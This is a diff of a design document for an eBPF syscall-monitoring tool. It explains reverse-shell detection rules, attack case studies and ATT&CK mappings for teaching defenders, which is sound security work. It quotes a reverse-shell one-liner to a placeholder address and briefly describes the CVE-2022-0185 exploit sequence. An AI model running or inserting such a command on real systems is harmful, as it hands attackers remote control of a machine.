@@ -15,9 +15,9 @@ Before eBPF, you had two options for kernel-level visibility:
 1. **Kernel modules** - Full access, but a bug crashes the system. Loading untrusted code into the kernel is inherently risky.
 2. **System call tracing (strace/ptrace)** - Safe but slow. ptrace-based tracing introduces 10-100x overhead on traced processes.
 
-eBPF gives you kernel-level visibility with user-space safety. The performance overhead is typically under 1%, and the verifier guarantees your program can't crash the kernel.
+eBPF gives you kernel-level visibility with user-space safety. The performance overhead is small (Isovalent measured 1.68% for Tetragon, which recorded every process start of a kernel build), and the verifier guarantees your program can't crash the kernel.
 
-This is why every major cloud security tool released since 2020 (Falco, Tetragon, Tracee, Datadog's runtime security) uses eBPF as its foundation.
+This is why cloud security tools such as Falco, Tetragon, Tracee, and Datadog's Workload Protection build on eBPF.
 
 ### How It Works
 
@@ -54,7 +54,7 @@ There are two main frameworks for writing eBPF programs:
 
 **BCC (BPF Compiler Collection)** compiles your eBPF C code at runtime using Clang/LLVM. The advantage is rapid development: you write C code as a Python string, load it, and go. The disadvantage is that every host needs LLVM and kernel headers installed, and each program uses ~80MB of memory.
 
-**libbpf with CO-RE** (Compile Once, Run Everywhere) compiles your eBPF program once at build time. The binary works across kernel versions thanks to BTF (BPF Type Format) metadata. Production tools like Tetragon use this approach because it's lighter (~9MB) and doesn't need compiler toolchains on production hosts.
+**libbpf with CO-RE** (Compile Once, Run Everywhere) compiles your eBPF program once at build time. The binary works across kernel versions thanks to BTF (BPF Type Format) metadata. Production tools like Tetragon use this approach because it's lighter (9 MB instead of 80 MB for the tool `opensnoop`) and doesn't need compiler toolchains on production hosts.
 
 This project uses BCC because we're building a learning tool, not a production agent. The Python API makes the code readable, and runtime compilation lets you experiment without a build step.
 
@@ -110,7 +110,7 @@ A single syscall in isolation is rarely suspicious. `openat` fires thousands of 
 
 Some events are suspicious on their own:
 
-- `setuid(0)` called by a process running as UID 1000 is almost always an escalation attempt
+- `setuid(0)` called by a process running as UID 1000 means it is about to become root. `sudo` and `su` do this as their job, so the program behind the call matters
 - `openat("/etc/shadow")` by a Python script is worth investigating
 - `init_module()` loading a kernel module is always notable
 - `ptrace(PTRACE_ATTACH, target_pid)` is a code injection primitive
@@ -136,13 +136,23 @@ No single syscall here is suspicious. Programs create sockets and connect to ser
 
 This tool implements this as a stateful rule: it maintains a sliding window of recent events per PID. When a shell execve arrives, it checks if there was a recent `connect` from the same PID or its parent.
 
+The connection can also come last. Common payloads for Node.js and Java start the shell first, then connect and copy data between the two. In `bash -i >& /dev/tcp/10.0.0.1/4444 0>&1`, the shell opens the connection itself. So when a `connect` arrives, the rule checks if the process is a shell or has just started one.
+
+Three details decide whether such a rule works:
+
+- **Which program is a shell?** When a process enters `execve`, it still has its old name. A Python script that starts a shell shows up as `comm=python3 filename=/bin/sh`, and `ls` typed into bash shows up as `comm=bash filename=/usr/bin/ls`. For an `execve`, the rule therefore looks at the program being started, not at the caller's name.
+- **Did the program really start?** The tool sees that `execve` was called, not whether it worked. When bash runs a script without a `#!` line, the kernel refuses to execute the file, and bash reads it itself. The last `execve` names the script, but the process is still bash. For a `connect`, the rule therefore looks at the current name of the process first.
+- **Which connections count?** `ls -l` and `id` can connect to a local name service over a Unix socket. Any program that looks up a host name connects UDP sockets, first to ask the DNS server and then to find out which of the addresses it could reach. `sudo` does that on many machines, so `sudo sh` would look like an attack. Only TCP connections over IPv4 and IPv6 count.
+
+A match is a reason to look, not proof. A program that downloads something and runs `sh -c` within ten seconds matches too.
+
 ### Real World Examples
 
-**2021 Log4Shell (CVE-2021-44228)**: The initial exploit triggered a JNDI lookup that downloaded and executed a payload. From a syscall perspective: the Java process (unexpected) called `connect()` to an external LDAP server, downloaded a class file, and then `execve()` spawned a shell. eBPF-based tools detected this in real time while WAFs were still being updated with signatures.
+**2021 Log4Shell (CVE-2021-44228)**: The initial exploit triggered a JNDI lookup that downloaded and executed a payload. From a syscall perspective: the Java process (unexpected) called `connect()` to an external LDAP server, downloaded a class file, and then `execve()` spawned a shell. A rule for this behavior works no matter what the request looks like. WAF rules had to be updated again and again, because attackers kept finding new ways to disguise the `${jndi:ldap` string.
 
-**2020 SolarWinds Supply Chain Attack**: The compromised Orion software made unusual outbound connections to `avsvmcloud.com`. Syscall tracing would have shown the Orion process calling `connect()` to DNS/HTTP endpoints that weren't in its normal communication pattern.
+**2020 SolarWinds Supply Chain Attack**: The compromised Orion software made unusual outbound connections to `avsvmcloud.com`. Orion runs on Windows, so this tool could not have watched it. On Linux, such a backdoor would show up as `connect()` calls to web servers that aren't in the program's normal communication pattern. Its DNS lookups would not stand out, because they go to the DNS server that the machine uses anyway.
 
-**Kubernetes Container Escapes**: CVE-2022-0185 exploited a heap overflow in the kernel's filesystem context handling. The exploit sequence involved `mount()` syscalls with crafted parameters from within a container, something that eBPF-based tools like Tetragon are specifically designed to catch.
+**Kubernetes Container Escapes**: CVE-2022-0185 is a heap overflow in the kernel's filesystem context handling. The public exploit opens a filesystem context with `fsopen()` and overflows it with a series of `fsconfig()` calls, which is enough to break out of a container. It never calls `mount()`, so a rule that watches only that syscall sees nothing. This tool also traces `fsopen` and reports that first step as a suspicious mount.
 
 ## MITRE ATT&CK Mapping
 
@@ -153,17 +163,25 @@ The MITRE ATT&CK framework provides a common language for categorizing adversary
 | Privilege Escalation | T1548 - Abuse Elevation Control | Privilege Escalation |
 | Sensitive File Read | T1003.008 - /etc/passwd and /etc/shadow | Credential Access |
 | SSH Key Access | T1552.004 - Private Keys | Credential Access |
-| Process Injection | T1055.008 - Ptrace System Calls | Defense Evasion |
+| Process Injection | T1055.008 - Ptrace System Calls | Stealth, Privilege Escalation |
 | Kernel Module Load | T1547.006 - Kernel Modules | Persistence |
 | Reverse Shell | T1059.004 - Unix Shell | Execution |
 | Persistence via Cron | T1053.003 - Cron | Persistence |
-| Log Tampering | T1070.002 - Clear Linux Logs | Defense Evasion |
+| Log Tampering | T1070.002 - Clear Linux Logs (T1685.006 since ATT&CK v19) | Defense Impairment |
 
 ## Common Pitfalls
 
 ### Pitfall: Assuming Syscall Names Are Stable
 
 System call naming varies between architectures and kernel versions. On x86_64, `open()` was replaced by `openat()` as the primary file-opening syscall. Always use the tracepoint interface (`syscalls:sys_enter_openat`) rather than kprobes on raw syscall functions, because tracepoints are stable ABI.
+
+### Pitfall: Watching One of Several Syscalls
+
+Linux often has more than one syscall for the same operation, and ordinary tools move to the newer one. On Debian 13, `insmod` and `modprobe` call `finit_module`, not `init_module`, and `mount` calls `fsopen` and `move_mount`, not `mount`. A rule that watches only the older name stays silent for the standard tools. An attacker can also pick the variant you forgot. For each rule, list every syscall that has the effect you care about. [02-ARCHITECTURE.md](02-ARCHITECTURE.md#traced-syscalls) has the list this tool uses.
+
+### Pitfall: Trusting the Names in Events
+
+The kernel reports the event, but the watched process chooses the names in it. A file name can contain the terminal codes for "go up one line and erase it". A tool that prints such a name unchanged erases its own last alert. A line break in a name forges a line of output, and a byte that is not valid text crashes a careless decoder. Treat every name as data: decode it without failing, escape it before it reaches a terminal, and never pass it to a markup or template language. [02-ARCHITECTURE.md](02-ARCHITECTURE.md#input-validation) shows where this tool does that.
 
 ### Pitfall: Ignoring Event Volume
 
